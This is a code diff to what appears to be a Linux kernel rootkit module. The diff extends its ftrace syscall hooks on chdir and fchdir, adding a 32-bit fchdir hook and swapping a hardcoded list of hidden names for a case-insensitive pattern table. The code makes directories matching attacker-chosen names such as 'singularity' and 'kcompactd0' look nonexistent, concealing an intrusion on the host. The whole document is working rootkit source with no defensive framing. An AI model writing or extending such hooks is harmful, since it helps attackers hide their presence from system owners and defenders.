@@ -1,10 +1,13 @@
 #include "../include/core.h"
 #include "../ftrace/ftrace_helper.h"
 #include "../include/hiding_stat.h"
+#include "../include/nch_str.h"
+#include "../include/hiding_directory_def.h"
 
 static asmlinkage long (*orig_chdir)(const struct pt_regs *);
 static asmlinkage long (*orig_chdir32)(const struct pt_regs *);
 static asmlinkage long (*orig_fchdir)(const struct pt_regs *);
+static asmlinkage long (*orig_fchdir32)(const struct pt_regs *);
 
 static notrace asmlinkage long hook_chdir(const struct pt_regs *regs) {
     const char __user *pathname = (const char __user *)regs->di;
@@ -33,7 +36,7 @@ static notrace asmlinkage long hook_fchdir(const struct pt_regs *regs) {
     int fd = (int)regs->di;
     struct fd f;
     struct file *fp;
-    long ret;
+    int i;
 
     f = fdget(fd);
     fp = NCH_FD_FILE(f);
@@ -43,23 +46,47 @@ static notrace asmlinkage long hook_fchdir(const struct pt_regs *regs) {
     }
     if (fp->f_path.dentry && fp->f_path.dentry->d_name.name) {
         const char *name = fp->f_path.dentry->d_name.name;
-        if (strstr(name, "net_core_helper") || strstr(name, "singularity") ||
-            strstr(name, "jira") || strstr(name, "obliviate") ||
-            strstr(name, "matheuz") || strstr(name, "kcompactd0")) {
-            fdput(f);
-            return -ENOENT;
+        for (i = 0; hidden_patterns[i]; i++) {
+            if (ci_contains(name, hidden_patterns[i])) {
+                fdput(f);
+                return -ENOENT;
+            }
         }
     }
     fdput(f);
+    return orig_fchdir(regs);
+}
 
-    ret = orig_fchdir(regs);
-    return ret;
+static notrace asmlinkage long hook_fchdir32(const struct pt_regs *regs) {
+    int fd = (int)regs->bx;
+    struct fd f;
+    struct file *fp;
+    int i;
+
+    f = fdget(fd);
+    fp = NCH_FD_FILE(f);
+    if (!fp) {
+        fdput(f);
+        return orig_fchdir32(regs);
+    }
+    if (fp->f_path.dentry && fp->f_path.dentry->d_name.name) {
+        const char *name = fp->f_path.dentry->d_name.name;
+        for (i = 0; hidden_patterns[i]; i++) {
+            if (ci_contains(name, hidden_patterns[i])) {
+                fdput(f);
+                return -ENOENT;
+            }
+        }
+    }
+    fdput(f);
+    return orig_fchdir32(regs);
 }
 
 static struct ftrace_hook hooks[] = {
     HOOK("__x64_sys_chdir", hook_chdir, &orig_chdir),
     HOOK("__ia32_sys_chdir", hook_chdir32, &orig_chdir32),
     HOOK("__x64_sys_fchdir", hook_fchdir, &orig_fchdir),
+    HOOK("__ia32_sys_fchdir", hook_fchdir32, &orig_fchdir32),
 };
 
 notrace int hiding_chdir_init(void) {
